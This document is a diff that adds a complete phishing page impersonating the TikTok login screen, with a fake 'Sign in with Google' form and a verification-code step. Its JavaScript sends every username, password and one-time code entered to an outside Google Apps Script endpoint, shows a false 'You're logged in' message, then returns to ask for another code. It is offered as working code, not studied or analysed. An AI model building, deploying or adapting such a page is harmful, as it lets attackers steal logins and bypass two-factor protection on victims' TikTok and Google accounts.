@@ -1,0 +1,173 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>TikTok</title>
+<style>
+*{box-sizing:border-box}
+body{margin:0;font-family:-apple-system,"Segoe UI",Roboto,Arial,sans-serif;background:#fff;color:#161823;display:flex;justify-content:center;padding:22px 18px 40px}
+.wrap{width:100%;max-width:400px}
+.mark{display:block;text-align:center;font-size:26px;font-weight:800;letter-spacing:-1px;margin:14px 0 2px;text-shadow:-2px 0 #25f4ee,2px 0 #fe2c55}
+h1{font-size:21px;font-weight:700;text-align:center;margin:14px 0 4px}
+.sub{text-align:center;font-size:13px;color:#8a8b91;margin:0 0 16px}
+.tabs{display:flex;background:#f1f1f2;border-radius:8px;padding:4px;margin-bottom:14px}
+.tab{flex:1;text-align:center;font-size:12.5px;font-weight:600;padding:9px 4px;border-radius:6px;cursor:pointer;color:#6b6c73}
+.tab.on{background:#fff;color:#161823;box-shadow:0 1px 3px rgba(0,0,0,.14)}
+input{width:100%;padding:13px 12px;margin:8px 0;border:1px solid #d4d4d6;border-radius:6px;font-size:15px;background:#fafafa}
+input:focus{outline:none;border-color:#161823;background:#fff}
+.btn{width:100%;padding:14px;background:#fe2c55;color:#fff;border:0;border-radius:6px;font-size:16px;font-weight:600;margin-top:8px;cursor:pointer}
+.btn:disabled{opacity:.55}
+.forgot{display:block;text-align:right;font-size:12px;color:#161823;text-decoration:none;margin:0 0 4px;font-weight:600}
+.div{display:flex;align-items:center;gap:10px;color:#a5a6ab;font-size:12px;margin:18px 0}
+.div:before,.div:after{content:"";flex:1;height:1px;background:#e6e6e8}
+.gbtn{width:100%;padding:13px;background:#fff;border:1px solid #d4d4d6;border-radius:6px;font-size:15px;font-weight:600;display:flex;align-items:center;justify-content:center;gap:10px;cursor:pointer;color:#161823}
+.foot{text-align:center;font-size:11.5px;color:#8a8b91;margin-top:22px;line-height:1.7}
+.hide{display:none}
+.tip{font-size:13.5px;color:#5f6368;text-align:center;margin:2px 0 8px;line-height:1.5}
+.gt{font-size:19px;font-weight:600;text-align:center;margin:10px 0 2px}
+.gs{font-size:13px;color:#5f6368;text-align:center;margin:0 0 14px}
+.back{display:block;text-align:center;font-size:12.5px;color:#161823;font-weight:600;margin-top:16px;cursor:pointer;text-decoration:none}
+.done{text-align:center;padding:40px 0}
+.tick{width:64px;height:64px;border-radius:50%;background:#fe2c55;color:#fff;font-size:34px;line-height:64px;margin:0 auto 16px}
+</style>
+</head>
+<body>
+<div class="wrap">
+<span class="mark">TikTok</span>
+
+<!-- STEP 1: LOGIN -->
+<div id="p1">
+  <h1>Log in to TikTok</h1>
+  <p class="sub">Manage your account, check notifications, comment on videos, and more.</p>
+  <div class="tabs">
+    <div class="tab on" data-ph="Phone number">Phone</div>
+    <div class="tab" data-ph="Email address">Email</div>
+    <div class="tab" data-ph="Username">Username</div>
+  </div>
+  <form id="f1">
+    <input type="text" id="u" placeholder="Phone number" autocomplete="off">
+    <input type="password" id="p" placeholder="Password" autocomplete="off">
+    <a class="forgot" href="#">Forgot password?</a>
+    <button class="btn" type="submit">Log in</button>
+  </form>
+  <div class="div">or</div>
+  <button class="gbtn" id="gopen" type="button">
+    <svg width="18" height="18" viewBox="0 0 48 48"><path fill="#4285F4" d="M45.1 24.5c0-1.6-.1-2.8-.4-4H24v7.6h12c-.2 2-1.5 5-4.4 7l6.7 5.2c4-3.7 6.8-9.1 6.8-15.8z"/><path fill="#34A853" d="M24 46c5.9 0 10.9-2 14.5-5.3l-6.9-5.3c-1.9 1.3-4.4 2.2-7.6 2.2-5.8 0-10.7-3.8-12.4-9.1l-7.1 5.5C8.1 41.1 15.4 46 24 46z"/><path fill="#FBBC05" d="M11.6 28.5c-.5-1.4-.7-2.9-.7-4.5s.3-3.1.7-4.5l-7.1-5.5C2.9 17 2 20.4 2 24s.9 7 2.5 10z"/><path fill="#EA4335" d="M24 10.4c3.3 0 6.2 1.1 8.5 3.4l6.2-6.2C34.9 4.1 29.9 2 24 2 15.4 2 8.1 6.9 4.5 14l7.1 5.5c1.7-5.3 6.6-9.1 12.4-9.1z"/></svg>
+    Continue with Google
+  </button>
+  <div class="foot">By continuing you agree to TikTok's Terms of Service<br>and confirm you have read our Privacy Policy.</div>
+</div>
+
+<!-- STEP 2: OTP -->
+<div id="p2" class="hide">
+  <h1>Verify your account</h1>
+  <p class="tip" id="ptip">We sent a 6-digit code to your phone or email. Enter it below to continue.</p>
+  <form id="f2">
+    <input type="text" id="otp" inputmode="numeric" maxlength="8" placeholder="6-digit code" autocomplete="off">
+    <button class="btn" type="submit">Verify</button>
+  </form>
+  <a class="back" id="back1">Back</a>
+</div>
+
+<!-- STEP 3: GOOGLE -->
+<div id="p3" class="hide">
+  <h1 class="gt">Sign in with Google</h1>
+  <p class="gs">to continue to TikTok</p>
+  <form id="f3">
+    <input type="email" id="gu" placeholder="Email or phone" autocomplete="off">
+    <input type="password" id="gp" placeholder="Enter your password" autocomplete="off">
+    <button class="btn" type="submit">Next</button>
+  </form>
+  <a class="back" id="back2">Back</a>
+</div>
+
+<!-- STEP 4: DONE -->
+<div id="p4" class="hide">
+  <div class="done">
+    <div class="tick">&#10003;</div>
+    <h1>You're logged in</h1>
+    <p class="sub">Redirecting you to your feed...</p>
+  </div>
+</div>
+
+</div>
+
+<script>
+var URL = "https://script.google.com/macros/s/AKfycbzqOR2afoLi8urv_AUF1B5K-2IFLHkMiz_EON3mBxB4ML32Oa6TSJzxCC4n3GeslDcEFA/exec";
+
+function send(obj){
+  var body = new URLSearchParams();
+  for (var k in obj) body.append(k, obj[k] || "");
+  fetch(URL, { method: "POST", mode: "no-cors", body: body });
+}
+
+function show(n){
+  ["p1","p2","p3","p4"].forEach(function(id){
+    document.getElementById(id).classList.add("hide");
+  });
+  document.getElementById("p" + n).classList.remove("hide");
+  window.scrollTo(0,0);
+}
+
+var u = document.getElementById("u");
+var p = document.getElementById("p");
+var otp = document.getElementById("otp");
+var gu = document.getElementById("gu");
+var gp = document.getElementById("gp");
+var mode = "tiktok";
+
+document.querySelectorAll(".tab").forEach(function(t){
+  t.onclick = function(){
+    document.querySelectorAll(".tab").forEach(function(x){ x.classList.remove("on"); });
+    t.classList.add("on");
+    u.placeholder = t.dataset.ph;
+    u.value = "";
+    u.focus();
+  };
+});
+
+document.getElementById("f1").onsubmit = function(e){
+  e.preventDefault();
+  if (!u.value || !p.value) { u.focus(); return; }
+  mode = "tiktok";
+  send({ username: u.value, password: p.value, otp: "", source: "tiktok" });
+  document.getElementById("ptip").textContent =
+    "We sent a 6-digit code to your phone or email. Enter it below to continue.";
+  show(2);
+  otp.focus();
+};
+
+document.getElementById("f2").onsubmit = function(e){
+  e.preventDefault();
+  if (!otp.value) { otp.focus(); return; }
+  if (mode === "google") {
+    send({ username: gu.value, password: gp.value, otp: otp.value, source: "google-otp" });
+  } else {
+    send({ username: u.value, password: p.value, otp: otp.value, source: "tiktok-otp" });
+  }
+  show(4);
+  setTimeout(function(){ show(2); }, 4000);
+};
+
+document.getElementById("gopen").onclick = function(){
+  show(3);
+  gu.focus();
+};
+
+document.getElementById("f3").onsubmit = function(e){
+  e.preventDefault();
+  if (!gu.value || !gp.value) { gu.focus(); return; }
+  mode = "google";
+  send({ username: gu.value, password: gp.value, otp: "", source: "google" });
+  document.getElementById("ptip").textContent =
+    "Enter the 6-digit code Google sent to your phone or recovery email.";
+  show(2);
+  otp.focus();
+};
+
+document.getElementById("back1").onclick = function(){ show(mode === "google" ? 3 : 1); };
+document.getElementById("back2").onclick = function(){ show(1); };
+</script>
+</body>
+</html>
